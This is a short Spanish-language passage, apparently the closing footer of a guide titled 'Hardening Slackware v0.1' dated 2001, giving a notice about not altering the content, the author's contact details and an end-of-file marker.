+  el contenido del mismo bajo ningun concepto. Si deseas aportar alguna cosa
+  o hacer algun comentario ponte en contacto con el autor:
+
+  Pau Oliva Fora (aka pof) - <pau@eSlack.org>
+  http://pof.eSlack.org
+  Hardening Slackware v0.1 (20011215)
+
+
+<EOF>
